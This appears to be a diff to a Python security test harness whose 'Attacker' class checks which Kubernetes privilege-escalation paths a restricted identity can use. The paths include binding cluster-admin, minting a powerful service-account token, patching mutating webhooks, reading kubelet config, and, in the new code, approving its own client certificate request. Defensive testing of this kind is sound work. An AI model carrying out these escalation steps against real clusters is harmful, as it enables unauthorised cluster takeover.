@@ -39,6 +39,7 @@ KINDS = (
     "clusterroles,clusterrolebindings"
 )
 CLUSTER, SECRETS, NOTHING = "the cluster", "every Secret", ""
+OPENSSL = shutil.which("openssl") or "openssl"
 DOCKER = shutil.which("docker") or "docker"
 HOOKS = "mutatingwebhookconfigurations"
 
@@ -227,15 +228,34 @@ class Attacker:
     def may(self, verb: str, resource: str, *more: str) -> bool:
         return self.does("auth", "can-i", verb, resource, *more, "--quiet")
 
-    def signs(self, signer: str) -> bool:
-        """A signer is no resource the server lists, so `kubectl auth can-i` cannot ask about one."""
-        review = {
-            "apiVersion": "authorization.k8s.io/v1",
-            "kind": "SelfSubjectAccessReview",
-            "spec": {"resourceAttributes": {"group": CERTS, "resource": "signers", "verb": "approve", "name": signer}},
-        }
-        said = kubectl(*self.base, "create", "-f", "-", "-o", "jsonpath={.status.allowed}", stdin=review)
-        return said[1].strip() == "true"
+    def certifies(self) -> bool:
+        """Whether it gets a certificate request of its own approved, for a client of the API server."""
+        with tempfile.TemporaryDirectory() as tmp:
+            made = [OPENSSL, "req", "-new", "-newkey", "rsa:2048", "-nodes", "-keyout", f"{tmp}/k", "-subj", "/CN=x"]
+            pem = subprocess.run(made, capture_output=True, timeout=60, check=True).stdout
+            name = f"one-node-{self.who.replace(':', '-')}"
+            wanted = {
+                "apiVersion": f"{CERTS}/v1",
+                "kind": "CertificateSigningRequest",
+                "metadata": {"name": name},
+                "spec": {
+                    "request": base64.b64encode(pem).decode(),
+                    "signerName": "kubernetes.io/kube-apiserver-client",
+                    "usages": ["client auth"],
+                },
+            }
+            code, said = kubectl(*self.base, "create", "-f", "-", "-o", "json", stdin=wanted)
+            if code:
+                return False
+            asked = json.loads(said)
+            yes = {"type": "Approved", "status": "True", "reason": "test", "message": "test"}
+            path = Path(tmp) / "approval.json"
+            path.write_text(json.dumps({**asked, "status": {"conditions": [yes]}}))
+            to = f"/apis/{CERTS}/v1/certificatesigningrequests/{name}/approval"
+            code, said = kubectl(*self.base, "replace", "--raw", to, "-f", str(path))
+            print(f"{self.who} approves its own certificate: {code} {said[:200] if code else ''}")
+            kubectl("delete", "certificatesigningrequest", name)
+            return code == 0
 
     def attacks(self) -> list[str]:
         """The attacks that work."""
@@ -255,7 +275,6 @@ class Attacker:
             "type": "kubernetes.io/service-account-token",
             "metadata": {**named, "annotations": {"kubernetes.io/service-account.name": POWERFUL}},
         }
-        approval = "certificatesigningrequests.certificates.k8s.io"
         shell = kubectl(*self.base, "-n", OTHER, "exec", "boss", "--", "/no-such-program")[1].lower()
         tried = {
             "bind": self.does("create", "clusterrolebinding", "p", "--clusterrole=cluster-admin", "--user=x", dry)
@@ -284,9 +303,7 @@ class Attacker:
             "webhook": any(self.may(v, hooks) for v in ("create", "update", "patch"))
             or self.may("patch", f"{hooks}/one-node-hook"),
             "kubelet": self.does("get", "--raw", f"/api/v1/nodes/{self.node}/proxy/configz"),
-            "certificate": self.may("create", approval)
-            and self.may("update", approval, "--subresource=approval")
-            and self.signs("kubernetes.io/kube-apiserver-client"),
+            "certificate": self.certifies(),
         }
         return [k for k, worked in tried.items() if worked]
 
